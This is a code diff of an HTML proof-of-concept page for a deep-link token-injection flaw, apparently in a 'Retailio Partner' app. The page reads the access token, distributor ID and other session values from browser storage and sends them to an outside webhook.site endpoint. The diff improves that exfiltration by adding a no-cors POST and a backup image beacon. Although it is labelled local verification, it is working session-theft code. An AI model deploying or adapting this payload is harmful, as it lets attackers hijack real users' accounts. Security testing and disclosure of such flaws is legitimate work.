@@ -5,19 +5,24 @@
   <title>PoC capture page (local only)</title>
   <style>
     body { font-family: monospace; background: #101010; color: #0f0; padding: 16px; }
-    .row { margin-bottom: 10px; }
+    .row { margin-bottom: 10px; word-break: break-all; }
     .label { color: #6cf; }
     .warn { color: #f55; font-weight: bold; }
+    .ok { color: #0f0; font-weight: bold; }
   </style>
 </head>
 <body>
   <h2>Deep-link token-injection capture (local verification only)</h2>
   <p class="warn">This page is running at: <span id="origin"></span></p>
+  <p>If the Retailio Partner app opened this via the vulnerable deep link,
+     the real session's values should appear below.</p>
   <div id="out"></div>
 
   <script>
+    // ---------- 1. Show origin ----------
     document.getElementById('origin').textContent = window.location.origin;
 
+    // ---------- 2. Keys to check ----------
     var keysToCheck = [
       ['localStorage',   'ngStorage-accessToken'],
       ['localStorage',   'ngStorage-currentDistributorId'],
@@ -32,11 +37,12 @@
 
     var out = document.getElementById('out');
     var foundToken = false;
-    var captured = {};          // <-- collect everything
+    var captured = {};   // <-- collect everything we find
 
+    // ---------- 3. Read storage and render rows ----------
     keysToCheck.forEach(function (pair) {
       var store = pair[0] === 'localStorage' ? window.localStorage : window.sessionStorage;
-      var value = store.getItem(pair[1]);        // <-- local to callback, fine
+      var value = store.getItem(pair[1]);
 
       var row = document.createElement('div');
       row.className = 'row';
@@ -44,26 +50,53 @@
                       (value === null ? '(not present)' : value);
       out.appendChild(row);
 
-      if (value !== null) captured[pair[1]] = value;   // <-- store for exfil
-      if (pair[1] === 'ngStorage-accessToken' && value) foundToken = true;
+      if (value !== null) {
+        captured[pair[1]] = value;               // store for exfil
+      }
+      if (pair[1] === 'ngStorage-accessToken' && value) {
+        foundToken = true;
+      }
     });
 
+    // ---------- 4. Verdict ----------
     var verdict = document.createElement('div');
-    verdict.className = 'row warn';
+    verdict.className = 'row ' + (foundToken ? 'ok' : 'warn');
     verdict.textContent = foundToken
       ? 'RESULT: the real session access token was readable from this page\'s origin.'
       : 'RESULT: no access token found here -- the chain did not leak into this origin.';
     out.appendChild(verdict);
 
-    // ---- fixed exfiltration ----
-    const baseUrl = "https://webhook.site/c0b99e6f-5b44-4d05-873a-a5b368e89519";
-    const params = new URLSearchParams(captured);   // send all captured keys
-    // optionally tag the origin so you know which page leaked:
-    params.set('_origin', window.location.origin);
+    // ---------- 5. Send to webhook ----------
+    var baseUrl = "https://webhook.site/c0b99e6f-5b44-4d05-873a-a5b368e89519";
 
-    fetch(`${baseUrl}?${params.toString()}`, { method: "GET" })
-      .then(function (r) { console.log("Sent successfully, status", r.status); })
-      .catch(function (e) { console.error("Error:", e); });
+    // Tag the origin so you know which page leaked
+    captured._origin = window.location.origin;
+    captured._time   = new Date().toISOString();
+
+    console.log("CAPTURED:", captured);
+
+    // --- 5a. POST JSON (recommended) ---
+    // no-cors + text/plain works from any origin including file://
+    // webhook.site still shows the full body under "Content / Raw Content"
+    fetch(baseUrl, {
+      method: "POST",
+      mode: "no-cors",
+      headers: { "Content-Type": "text/plain" },
+      body: JSON.stringify(captured)
+    })
+      .then(function () { console.log("POST sent (no-cors, response opaque)"); })
+      .catch(function (e) { console.error("POST error:", e); });
+
+    // --- 5b. Optional: also fire a GET with query string as a backup ---
+    // Comment this block out if you only want the POST.
+    try {
+      var params = new URLSearchParams(captured);
+      var img = new Image();
+      img.src = baseUrl + "?" + params.toString();
+      console.log("GET beacon fired, length =", params.toString().length);
+    } catch (e) {
+      console.error("beacon error:", e);
+    }
   </script>
 </body>
 </html>
